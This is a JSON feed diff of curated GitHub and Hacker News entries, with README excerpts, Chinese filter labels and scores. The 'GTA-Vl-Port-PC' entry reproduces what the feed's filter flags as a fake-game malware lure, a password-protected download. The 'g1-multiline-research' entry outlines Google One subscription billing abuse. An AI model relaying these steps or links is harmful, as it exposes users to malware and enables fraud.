+  "body": "All-in-one Liquid Glass theme, native titlebar sync, quota reset countdown, auto-compact context & Token/USD monitor plugin for Google Antigravity 2.0\n\nREADME 節錄： AGY Beautify Google Antigravity 2.0 模块化全能美化、插件冲突检测、免 TUN/CLI 代理与 Token/首字速度监控套件 简体中文 · English --- **AGY Beautify v2.2.1** 是一款专为 **Google Antigravity 2.0** 打造的纯原生、零侵入模块化美化与效率套件：支持 **Windows / macOS / Linux** 全平台，零第三方依赖，不修改客户端 `app.asar` 与任何程序文件，**零封号风险**；全部 **14 项功能**均可按需自由勾选 DIY，关闭即零残留，卸载一键还原。 ## v2.2.1 修复与升级（交互卡片 + 防抢跑精准推送） - **📱 飞书 / 企微交互式项目与对话切换卡片（告别纯手打 `/use`）**： - 手机发送 **`项目`**（或 `/projects` / `/p`）即可弹出**可点击的项目列表卡片**（自动区分同名工作区如 `gemini/pipe` 与 `Desktop/pipe`），点选项目即可展开该项目下最近对话，一键 **「✨ 在此项目新建对话」**（后台静默创建到对应 `projectId`，不切桌面窗口）； - 发送 **`对话`**（`/list`）可点选具体对话立即后台静默锁定；完成推送、状态、审批卡片也同步附带快捷操作按钮（如 `✅ 远程放行`、`📸 查看桌面`、`📂 切换项目`、`💬 切换对话`）； - **零配置数字直选兜底**：即使飞书后台尚未开通 `card.action.trigger` 卡片回调，看到项目/对话列表后 **3 分钟内直接回复数字 `1`–`9`** 同样立即切换，企微长文本卡片自动回退完整 Markdown 避免截断。 - **✅ 修复 Bot 在任务未真正完成时“抢跑推送”的问题**： - 新增 `evaluateTurnCompletion()` 全链路完成门控：统一校验官方 `runState`、SQLite 步骤流与工具状态；若仍存在未完成的后台命令（` /task- `，排除守护服务 `IsDaemon` 与定时提醒）、执行中工具步、中途带工具调用的 `step_type=15` 中间汇报、运行中的内置子代理（`ListConversations(parentConversationId)`）或外部 DSH 子代理，一律阻止抢跑； - 新增 **连续 2 次空闲确认 + 250ms WAL 落盘防抖** 与桌面端 `imNotifyTurnFinished` **1.2s 复检移交后台监听** 机制，真正等最后一步规划器总结落盘才推回完整结果（若任务被取消 `status=7` 则静默丢弃）。 - **🛡️ 稳定性与安全边界全面加固**： - 修复 `injector.mjs` 页面初始化变量暂存死区（TDZ）防止插件偶发掉线； - 收紧桌面端待审批按钮识别（排除插件自身 UI/正文代码块，要求位于授权对话框或含配对的拒绝/取消按钮）并按会话作用域隔离，切换对话不再误报旧审批弹窗； - 当手机端在后台锁定另一对话时，禁止 ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Antigravity 代理開發工具外掛，含遠端機器人與 Token 監控"
+  },
+  "scores": [
+   48,
+   52
+  ],
+  "score": 50,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "OpenSSH: \"switch default key type generated to ECDSA NISTP384\"",
+  "url": "https://github.com/openssh/openssh-portable/commit/5b63da24d393ec5f08ec4371e09b692fc86587a8",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T12:51:07.000Z",
+  "body": "https://www.undeadly.org/cgi?action=article;sid=202612051219... https://web.archive.org/web/20261205154533/https://www.undea... Comments URL: https://news.ycombinator.com/item?id=50772977 Points: 579 # Comments: 292",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "OpenSSH 屬開發者基礎工具，與寫程式環境相關"
+  },
+  "scores": [
+   45,
+   45
+  ],
+  "score": 45,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "MiniMax-AI/MiniMax-M4",
+  "url": "https://github.com/MiniMax-AI/MiniMax-M4",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1038,
+  "language": null,
+  "topics": [],
+  "publishedAt": "2026-12-03T07:05:26Z",
+  "body": "\n\nREADME 節錄： ## Release Status We will release the weights soon. ## Introducing MiniMax M4. MiniMax-M4 Technical Report (PDF) We present MiniMax-M4, an open-weight, natively multimodal Mixture-of-Experts (MoE) model with 2.74T total parameters, 66B active parameters per token, and a 1M-token context window. To con- tinue scaling model intelligence, we maximize compute efficiency through deep model–system co- design while expanding our usable compute capacity across a broader range of accelerators. Through hardware-aware model design, we push training and inference workloads to the hardware power wall, achieving high compute utilization. To mitigate HBM capacity constraints across diverse hardware, we introduce MiniMax Sparse Attention 2 (MSA2) alongside MFlashKV, enabling runtime KV caches to be offloaded directly to SSDs without compromising latency. Building on these foundations, we adopt a scale-out-then-scale-in strategy to scale the compute devoted to reinforcement learning (RL): we scale out across multiple clusters, collaborating with domain experts to train specialized models in paral- lel, and then scale in by consolidating their capabilities into a single unified model via multi-teacher on-policy distillation (MOPD). Evaluations show that M4 advances the intelligence frontier of open- weight models, demonstrating competitive performance on long-horizon coding and agentic tasks. At the same time, it delivers high inference efficiency—on the Ascend 950DT accelerator, ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源權重多模態 MoE 模型發布，與 AI 模型實質相關"
+  },
+  "scores": [
+   64,
+   65
+  ],
+  "score": 64,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "biTQ-m/awesome-antigravity-plugins",
+  "url": "https://github.com/biTQ-m/awesome-antigravity-plugins",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 152,
+  "language": "Python",
+  "topics": [
+   "agent-skills",
+   "agy",
+   "ai-agents",
+   "ai-coding",
+   "antigravity",
+   "antigravity-ide",
+   "antigravity-plugin",
+   "antigravity-plugins",
+   "antigravity-skills",
+   "awesome",
+   "awesome-list",
+   "awesome-lists",
+   "best-antigravity-plugins",
+   "gemini",
+   "google-antigravity",
+   "google-gemini",
+   "mcp",
+   "mcp-apps",
+   "mcp-servers"
+  ],
+  "publishedAt": "2026-11-23T01:47:25Z",
+  "body": "🌟 Curated list of awesome Google Antigravity plugins, UI Sidecars, Desktop HUDs, CLI statuslines, MCP bundles, Skills & Marketplace extensions (English / 中文)\n\nREADME 節錄： Awesome Antigravity Plugins **English** · 简体中文 · Web Directory · 🛡️ Security Policy *A curated, **security-audited** directory of open-source plugins, Auxiliary Pane UI sidecars, interactive MCP Apps, macOS/Desktop HUDs, CLI statuslines, multi-agent workflows, and official Marketplace extensions for **Google Antigravity (`agy` CLI & Antigravity 2.0 Desktop/IDE)**—every entry labeled with a **5-tier permission boundary** (`🛡️` `🟢` `🔵` `🟡` `🔴`) and continuously verified via **hourly PR security triage & daily commit-diff static audits**.* --- > [!NOTE] > **What is an Antigravity Plugin?** > In Google Antigravity, a **plugin** (`plugin.json`) is a single namespaced bundle that installs, enables, and disables as one unit—combining **UI Sidecars** (`sidecars/`), **Interactive MCP Apps** (`ui://` resources rendered inline, in `aux_pane`, or full-page in `global`), **Skills** (`skills/ /SKILL.md`), **MCP Servers** (`mcp_config.json`), **Lifecycle Hooks** (`hooks.json`), **Rules** (`rules/AGENTS.md`), and **Subagents** (`agents/`). ## Security & Trust Tiers > [!IMPORTANT] > **🛡️ Security-First Curation — Hourly PR Triage & Daily Commit-Diff Audit** > Coding-agent extensions run inside local workspaces with potential shell, `MCP`, and prompt-rule access. Open Pull Requests undergo automated schema & security t",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Antigravity 外掛／MCP／agent skills 彙整，與 coding agent 開發直接相關"
+  },
+  "scores": [
+   31,
+   58
+  ],
+  "score": 44,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Your Attention Costs $100k",
+  "url": "https://tornikeo.com/your-attention-costs-100k",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T10:41:53.000Z",
+  "body": "Article URL: https://tornikeo.com/your-attention-costs-100k/ Comments URL: https://news.ycombinator.com/item?id=50772169 Points: 1086 # Comments: 456",
+  "prefilter": {
+   "label": "UNKNOWN",
+   "reason": "僅有標題與HN連結，無內文可判斷是否與開發相關"
+  },
+  "scores": [
+   22,
+   30
+  ],
+  "score": 26,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "RX-003/g1-multiline-research",
+  "url": "https://github.com/RX-003/g1-multiline-research",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 864,
+  "language": "Python",
+  "topics": [],
+  "publishedAt": "2026-12-03T15:07:52Z",
+  "body": "Google One 多商品订阅链路复现笔记：操作手册 + 踩坑清单\n\nREADME 節錄：# Google One 多商品订阅链路 · 复现笔记 > **免责声明**：本项目为技术研究与排错记录，仅适用于你本人拥有的账号与合规支付方式。文中行为都是特定时间点的实测结果，平台策略随时可能变化。不鼓励也不授权任何违反服务条款的使用方式，作者不对使用后果承担责任。不同意请立即停止阅读。 围绕 Google Play 多商品订阅（基础项 + 附加项）的链路研究： 从低价组合起步，通过 item 级换购把计划项换成高阶项，最后移除基础项使权益真正生效。 ## 下载 不想 clone 就直接拿发行版： | 包 | 内容 | |---|---| | g1-tool-v0.1.0.zip | 控制台工具（Windows）：3 个入口 + 18 个脚本 + 说明 + 状态文件示例 | | g1-docs-v0.1.0.zip | 操作手册 + 踩坑清单，纯文本 | 其他版本见 Releases。`module_910.apk` 没放进包里，怎么准备写在包内 `modules/HOWTO.txt`。 ## 内容 | 文件 | 用途 | | --- | --- | | docs/RUNBOOK.md | 操作手册：环境自检 → 资格闸门 → 三阶段下单 → 权益验证 → 故障处理 | | docs/PITFALLS.md | 踩坑清单：现象 / 根因 / 处理 | | tool/ | Windows 控制台工具：菜单 / 单步注入 / 自检 / 状态同步 / 稳定验证 | | scripts/selfcheck.sh | 环境自检命令集 | ## 怎么用 - 要跑链路：把 `docs/RUNBOOK.md` 从头走一遍，闸门不过就别往下 - 要真操作：`tool/` 双击 `start.cmd`，装法和前提见 tool/README.md - 自己排错：查 `docs/PITFALLS.md` 的现象对照表 ## 三条最重要的结论 1. Play 显示有高阶订阅 **不等于**权益已开通，唯一判据是 Google One 应用首页的「当前方案」 2. 基础项不移除，权益不生效——会员等级按订阅的基础项判定 3. 第三步的顺序是**先在 Play 关掉「自动续费」（取消订阅）再拉起收银台**；顺序反了会 `responseCode 6`、收银台秒退 ## License MIT ",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "訂閱漏洞利用教學，與AI／開發工具無關"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "nagisanzenin/nonhuman",
+  "url": "https://github.com/nagisanzenin/nonhuman",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 148,
+  "language": "Python",
+  "topics": [
+   "agent-skills",
+   "ai-agents",
+   "claude-code",
+   "coding-agent",
+   "llm",
+   "swe-bench",
+   "token-optimization"
+  ],
+  "publishedAt": "2026-11-24T06:20:47Z",
+  "body": "Agent-first coding mode for any coding agent: -18% billed tokens on Claude Opus 5.5 and -23% on Gemini 4 Neon XHigh (16/16 SWE-Bench Pro, zero security loss, pre-registered).\n\nREADME 節錄： **Agent-first coding mode. One 700-token skill for any coding agent.** -C8FF2E?style=flat-square&labelColor=111114) -C8FF2E?style=flat-square&labelColor=111114) Install · Philosophy · Rules · Math · Benchmarks · Contribute · Limits · Brand --- ## Install ```bash # Claude Code (verified live) claude plugin marketplace add nagisanzenin/nonhuman claude plugin install nonhuman@nonhuman # Antigravity (verified live) agy plugin install https://github.com/nagisanzenin/nonhuman ``` All supported agents &amp; IDEs (Codex, Gemini CLI, Cursor, Windsurf, Cline, Copilot, Kiro, AGENTS.md) | Platform | Command | |---|---| | **Claude Code** *(verified live)* | `claude plugin marketplace add nagisanzenin/nonhuman` → `claude plugin install nonhuman@nonhuman` | | **Antigravity** *(verified live)* | `agy plugin install https://github.com/nagisanzenin/nonhuman` | | **Codex** | `codex plugin marketplace add nagisanzenin/nonhuman` → `codex plugin add nonhuman@nonhuman` | | **Gemini CLI** | `gemini extensions install https://github.com/nagisanzenin/nonhuman` | | **Cursor · Windsurf · Cline · Copilot · Kiro** | copy the platform file from `rules/` | | **AGENTS.md agents** *(OpenCode, Amp, Goose, Jules)* | append `rules/AGENTS.md` | --- ## Philosophy Agent-written code is increasingly read only by agents. Comments, pa",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "coding agent 技能，省 token 與 SWE-Bench 相關"
+  },
+  "scores": [
+   57,
+   61
+  ],
+  "score": 59,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "finiteloop/truss",
+  "url": "https://github.com/finiteloop/truss",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 844,
+  "language": "Rust",
+  "topics": [],
+  "publishedAt": "2026-11-30T05:06:40Z",
+  "body": "Truss is a programming language designed for agent-written software\n\nREADME 節錄：Truss # Truss ## Overview Truss is a programming language optimized for agent-written software. Truss aims to make software more reliable, secure, and performant by embracing the unique strengths of AI agents. Traditional programming languages were designed for the ergonomics of human authors, effectively optimizing for the convenience of writing code. Truss, in contrast, assumes code is no longer written by hand, but instead written by AI agents. This fundamental assumption changes most of the design considerations for Truss relative to traditional programming languages: | Traditional programming language | Truss | | --- | --- | | Optimize for human editing | Optimize for human verification | | Optimize for convenience | Optimize for correctness | | Minimize human authoring time | Spend tokens at authoring time to improve enduring correctness and performance | Rather than optimizing for authoring convenience, Truss requires quite a bit of reasoning at authoring time to verify a program's correctness and performance. That tradeoff is sensible for agent-written software because it is not a burden to the software engineer and the one-time token spend can produce software with enduring robustness. Popular programming languages like Rust are a small step in this direction, providing compile-time memory safety — making Rust code a bit harder to write for humans, but a fantastic language target for AI. T",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "為 AI agent 設計的新程式語言，與 coding agent 開發工具實質相關"
+  },
+  "scores": [
+   34,
+   37
+  ],
+  "score": 35,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "AetherLabsAI/GameAnything",
+  "url": "https://github.com/AetherLabsAI/GameAnything",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 126,
+  "language": "Python",
+  "topics": [
+   "ai-agents",
+   "claude-code",
+   "coding-agents",
+   "game-agent",
+   "game-content-generation",
+   "gamedev",
+   "gamemodding",
+   "generative-ai",
+   "interactive-storytelling",
+   "multimodal"
+  ],
+  "publishedAt": "2026-11-23T19:56:40Z",
+  "body": "Turn anything your like (photos, videos, novels, films, memories) into worlds you can play in games you love. Coding agents (Claude Code, Codex, Gemini CLI, OpenCode…) build, playtest and refine the mod while you just chat.\n\nREADME 節錄： **English** | 简体中文 GameAnything: From Any Inspirations to Playable Game Worlds Turn your memories and favourite stories into worlds you can play. 📊 Benchmark: GameAnything-Bench 🎬 Watch the full 2-minute trailer on the project page Give your coding agent a folder of photos, a novel or a film, and say what you want. GameAnything turns it into a mod for a game you already own: the places, the people, the story. You never write code. You talk to the agent in a local web page, pick from the cards it shows you, watch the playtest video, and say what to change. The agent builds, plays and fixes it, round after round. ## From your album to your game target picture -> game (Dream of the Red Chamber, same camera angle) --> Your material What it became in the game A novel. One line from Dream of the Red Chamber becomes the Grand View Garden in Minecraft. A real place. San Diego, the city of a memory, rebuilt in Cities: Skylines. Balboa Park photo: Christian David, Wikimedia Commons, CC BY-SA 4.0 A film. Harry Potter : from film scenes to the same places in Minecraft. ## How it works Open your agent in a terminal and say one sentence, like the ones in the examples. From then on everything happens in the browser. 1. **Drop in your material.** Photos, vid",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源專案用 coding agent 自動生成遊戲 mod，符合開發工具與遊戲開發主題"
+  },
+  "scores": [
+   63,
+   71
+  ],
+  "score": 67,
+  "picked": true,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "sarvarbekabdupattoyev/dictator-win",
+  "url": "https://github.com/sarvarbekabdupattoyev/dictator-win",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 759,
+  "language": "Python",
+  "topics": [
+   "ai-agent",
+   "dictation",
+   "telegram",
+   "whisper",
+   "windows"
+  ],
+  "publishedAt": "2026-12-03T11:33:09Z",
+  "body": "Dictator for Windows: an AI agent for your PC that types what you say. Dictation in any app, any model, Telegram under your rules.\n\nREADME 節錄：**English** | O'zbekcha | Русский # Dictator for Windows **Website:** diktator.uz — download and full description in English, Russian and Uzbek. **Feedback:** abdupattoyevsarvar@gmail.com · Telegram **Privacy:** PRIVACY.md. A Windows port of Telegram's Dictator for macOS. An AI agent (Hermes Agent) runs on your PC. It reads and writes in Telegram on your behalf (within the permissions you give it), controls Windows, and types your voice dictation into any app. You talk to the agent in the app's chat window or through your own Telegram bot. ## Installation Download `Dictator-Setup- .exe` from the **Releases** page and run it (Windows 10 1809+ or Windows 11, 64-bit). The setup is small (~4 MB) and downloads everything else by itself. It speaks Uzbek, English and Russian. What the installer asks, in order: 1. **Access** — \"for all users\" (UAC prompt, recommended) or \"only for me\". 2. **Permissions** — microphone (dictation), start with Windows, keep the PC awake while the agent works, and how the agent controls the computer: full control (native) or isolation (Docker). 3. **AI model** — ChatGPT plan, Claude, OpenAI, OpenRouter, Grok, Ollama Cloud, local Ollama (you pick the model), LM Studio, or \"later\". 4. **Speech model** — Whisper (`large-v3-turbo` automatically with an NVIDIA GPU, otherwise `small`). 5. **Required components** — Hermes",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Windows 語音聽寫 AI agent，整合 Telegram 與 Whisper，屬 AI 工具"
+  },
+  "scores": [
+   56,
+   60
+  ],
+  "score": 58,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "GTA-Vl-Port-PC/.github",
+  "url": "https://github.com/GTA-Vl-Port-PC/.github",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 713,
+  "language": null,
+  "topics": [
+   "cyberleak-launcher",
+   "game-software",
+   "grand-theft-auto",
+   "grand-theft-auto-v",
+   "gta",
+   "gta-six-pc",
+   "gta-v-windows",
+   "gta-vi-pc-hype",
+   "gta6-pc-port-windows",
+   "gtaiv",
+   "gtapc",
+   "leaked-assets"
+  ],
+  "publishedAt": "2026-12-04T14:53:13Z",
+  "body": "Grand Theft Auto VI takes players into the fictional state of Leonida, featuring the iconic Vice City alongside diverse environments, detailed streets, and an expansive criminal underworld.\n\nREADME 節錄：# Grand Theft Auto VI – PC System Requirements for 20 FPS Gameplay Password: github --- # Installation Instructions 1. Download the available GTA 6 PC package using the button above. 2. Extract the downloaded archive with a compatible file extraction utility. 3. When prompted for a password, enter **github** to unpack the files. 4. Follow the included setup instructions and check that your system meets the requirements below before attempting to launch the game. --- ## 🧠 Overview Grand Theft Auto VI is an ambitious open-world action-adventure experience built around a richly detailed environment, cinematic storytelling, dynamic characters, and a wide range of activities. Its world combines busy urban areas, coastal locations, highways, and varied landscapes, creating an environment where exploration and interaction play an important role. This PC configuration is aimed at users targeting approximately 20 FPS on lower-end hardware. It focuses on reducing the demands placed on the processor and graphics card by using a 720p resolution, the lowest available graphics preset, and an SSD for storage. A system with the listed components may provide a starting point for evaluating low-end performance, although actual results will depend on the final PC version, optimization, drivers, a",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "假冒GTA下載的灌星/惡意軟體repo，與開發無關"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "LumineResearch/Lumine2",
+  "url": "https://github.com/LumineResearch/Lumine2",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 662,
+  "language": "Python",
+  "topics": [],
+  "publishedAt": "2026-11-30T13:16:58Z",
+  "body": "\n\nREADME 節錄： Lumine 2: The First Generalist Agent that Completes Full-Length AAA Games English · 简体中文 **Lumine 2** is an open-source generalist game agent that watches the screen, plays with a keyboard and mouse, and thinks adaptively when needed just like a human. It completes full-length modern AAA games in real time and plays games it never saw during training. Built on **Qwen3.5-9B**, it observes 720p gameplay at 5 Hz and outputs keyboard and mouse actions at 30 Hz, using **SASH** two-timescale memory to combine the last 24 seconds of frames with thoughts from minutes ago. Powered by our custom real-time serving engine, it runs smoothly alongside the game on a **single RTX 5090 D v2** GPU. ## Overview - **First Agent to Complete Full AAA Main Storylines:** Completes the entire main storylines of *Cyberpunk 2077* (**23.7 h**, faster than the average human player) and *Marvel’s Spider-Man 2* (**~23 h**) autonomously from start to finish. Starting from a fresh account, it completes the Mondstadt storyline of *Genshin Impact* in **14.3 h** (Adventure Rank 19) and levels a new *World of Warcraft* character to **Level 31 in 21 h**. - **Zero-Shot Cross-Game Generalization:** Finishes the main storyline of the *Cyberpunk 2077: Phantom Liberty* expansion without having seen it during training. Across **35 evaluated games** (including **14 unseen titles** such as *Honkai: Star Rail* and *Phantom Blade Zero*), Lumine 2 sustains hours of progression. - **Runs on a Single Consumer GPU",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源遊戲通用 Agent，基於 Qwen 模型，屬 AI Agent 與遊戲開發"
+  },
+  "scores": [
+   52,
+   59
+  ],
+  "score": 55,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "3kh0/portal-2",
+  "url": "https://github.com/3kh0/portal-2",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 632,
+  "language": "C++",
+  "topics": [
+   "half-life",
+   "half-life-2",
+   "portal-2",
+   "portal2",
+   "steam",
+   "valve",
+   "valve-games",
+   "vpk",
+   "vpk-ecosystem",
+   "vpk-parser",
+   "vpk-viewer"
+  ],
+  "publishedAt": "2026-11-30T16:18:53Z",
+  "body": "The full source code for Portal 2, including some leftovers from Half-Life 2: Episode Three and other games from Source engine.\n\nREADME 節錄： # Portal 2 Source An archival mirror of the leaked Portal 2 / Source engine development tree. This archive contains 16,768 files, approximately 2.43 GB uncompressed. ## What's in here - Portal and Portal 2 client, server, and shared gameplay code under `game/`. - Source engine components, including rendering, networking, audio, particles, and scripting. - Hammer editor source, Valve Project Creator (VPC) scripts, development tools, and precompiled libraries. - Code directories for some other projects, including `ep3`, `sob`, `cstrike2`, `dota`, `infested`, and `swarm`. The presence of another project's directory does not establish that its complete source is included. This snapshot has not been built or verified as complete by this repository's maintainer. ## Where this came from I found the link floating around on a Reddit post by u/D4rkNFS on r/Portal and the comments claim that someone joined a Discord server and shared a GoFile link to an archive named `portal2_src`. Gabe Follower, a well known fella posted about the leak to Twitter including screenshots which adds to the credibility of the claim. I have personally verified that the details of the screenshots (file sizes and contents) match this repo 1 to 1. While we may likely not know 100% that this is 100% legit, the evidence is strong enough to warrant archiving it here for poster",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "遊戲引擎與關卡編輯器原始碼，屬遊戲開發範疇"
+  },
+  "scores": [
+   55,
+   51
+  ],
+  "score": 53,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "DimitriFourny/vibeOS",
+  "url": "https://github.com/DimitriFourny/vibeOS",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 614,
+  "language": "Rust",
+  "topics": [],
+  "publishedAt": "2026-12-04T07:40:42Z",
+  "body": "From-scratch arm64 OS in Rust with a desktop, written entirely by LLMs. Zero dependencies, 739 KiB kernel.\n\nREADME 節錄：# vibeOS An operating system for arm64, written from scratch in Rust — by language models. vibeOS is an experiment: can today's LLMs build a complete operating system, with a graphical desktop, and keep it small and fast? The code here was written by **Claude Opus 5.5** agents, organised and checked by **Claude Fable 5.2** acting as coordinator (briefs, code review, verification in QEMU, merges and a few small integration fixes). No code was written by hand: the human part was direction — what to build next, and the decisions the models asked for. It took four days (30 November – 3 December 2026). It boots in QEMU (`virt` machine) and uses no third-party code at all: the kernel, the libraries, the programs and the build tool depend only on Rust's `core`, `alloc` and, on the host, `std`. ## How light it is Measured on the release build, QEMU with HVF on Apple Silicon, 1 CPU, 512 MiB of RAM: | | | |---|---| | Kernel image | 739 KiB | | Whole system image (42 programs, fonts, CA roots) | 10.8 MiB | | Kernel entry to the first desktop frame on screen | 10 ms | | RAM in use, idle desktop | 11 MiB | | RAM in use with terminal, system monitor and calculator open | 30 MiB | | Third-party crates | 0 | | Lines of Rust | about 259,000 (kernel 34k, libraries 141k, programs 68k, build tool 14k) | Nothing polls and nothing spins: idle CPUs sleep in `wfi`, the scheduler is t",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "LLM 代理協作從零寫成的 Rust arm64 開源作業系統"
+  },
+  "scores": [
+   62,
+   55
+  ],
+  "score": 58,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "VRonGitHub/RustCord",
+  "url": "https://github.com/VRonGitHub/RustCord",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 566,
+  "language": "Rust",
+  "topics": [
+   "desktop-app",
+   "discord",
+   "discord-client",
+   "egui",
+   "electron-alternative",
+   "lightweight",
+   "linux",
+   "macos",
+   "native-app",
+   "rust",
+   "windows"
+  ],
+  "publishedAt": "2026-12-02T18:00:25Z",
+  "body": "Lightweight native Discord client for Windows, Linux and macOS, written in Rust. No Electron, no browser engine.\n\nREADME 節錄： # RustCord **A lightweight, native Discord client for Windows, Linux and macOS, written in Rust.** No Electron, no browser engine: one small program that looks and feels like Discord. 📦 Downloads • ⚡ Highlights • ✨ Showcase • 📊 Benchmarks • 🛠️ Quick Start • 📋 Features • 🧩 Rencord • 🏗️ Architecture • ❓ FAQ -0078d6) > [!WARNING] > RustCord is unofficial and not made or endorsed by Discord. Third-party clients are against > Discord's Terms of Service and could get your account flagged. Use it at your own risk. ## 📦 Downloads Everything is on the Releases page. **Windows:** run **`RustCordSetup- .exe`**. Windows 10 (1903 or newer) or Windows 11; no administrator rights needed. - The installer isn't code-signed, so SmartScreen may warn the first time: **More info → Run anyway**. - Check your download against its `.sha256` file with `(Get-FileHash -Algorithm SHA256 .\\RustCordSetup- .exe).Hash`. - Updating is running a newer installer: your settings and login stay. **Linux (experimental):** download **`RustCord- -linux-x86_64.tar.gz`**, unpack it and run `./install.sh` (for your account only, no root). It adds RustCord to your app menu; `./install.sh --uninstall` removes it again. - Needs a 64-bit distribution from 2022 or newer (Ubuntu 22.04+, Debian 12+, Fedora 36+, Arch…) with WebKitGTK 4.1 for the login page: `sudo apt install libwebkit2gtk-4.1-0` o",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Rust 開源輕量 Discord 客戶端，與開發工具及機器人生態相關"
+  },
+  "scores": [
+   51,
+   42
+  ],
+  "score": 46,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "ibelick/skills",
+  "url": "https://github.com/ibelick/skills",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 507,
+  "language": "Markdown",
+  "topics": [
+   "skills"
+  ],
+  "publishedAt": "2026-11-30T08:15:42Z",
+  "body": "Making things with agents.\n\nREADME 節錄： # Skills Making things with agents. Browse them on UI Skills. ## Install ```sh npx skills add ibelick/skills ``` From a local checkout, run `npx skills add .` in the repo root. ## Skills - extract-taste — Turn a site, image or video into a canvas of its taste: palette, fonts, type and key elements, rebuilt in real code. - session-reels — Turn past coding-agent sessions into a swipeable feed of short reels. - filming-software — Make product films with camera moves, hard cuts, and frame-by-frame rendering. - photographing-software — Make photographic images of software on realistic device screens. - device-frames — Frame screenshots, videos, and live mockups in device hardware. - create-canvas — Build a freeform canvas to explore and compare ideas. - component-canvas — Explore live UI components and their variants in a pan-and-zoom canvas. - create-design-md — Document an existing product’s design tokens and conventions in `DESIGN.md`. - improve-ui — Audit a product surface and write implementation plans for verified UI issues. - ui-skills-root — Find the smallest useful set of UI skills for a task. - baseline-ui — Clean up spacing, hierarchy, typography, and layout. - fixing-accessibility — Audit and fix accessibility issues in interfaces. - fixing-metadata — Fix page metadata, search previews, and social share cards. - fixing-motion-performance — Diagnose and fix animation jank. ## License MIT ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Agent 技能集，前端 UI／設計開發工具"
+  },
+  "scores": [
+   63,
+   78
+  ],
+  "score": 70,
+  "picked": true,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "xuliang2024/wechat-notify-agent",
+  "url": "https://github.com/xuliang2024/wechat-notify-agent",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 505,
+  "language": "Python",
+  "topics": [
+   "ai-agent",
+   "claude-code",
+   "codex",
+   "cursor",
+   "docker",
+   "notifications",
+   "push-notification",
+   "pushplus",
+   "python",
+   "self-hosted",
+   "serverchan",
+   "webhook",
+   "wechat",
+   "wechat-notify",
+   "wechat-push",
+   "wechat-work",
+   "wecom",
+   "wecom-push",
+   "wecomchan",
+   "weixin"
+  ],
+  "publishedAt": "2026-11-30T09:07:21Z",
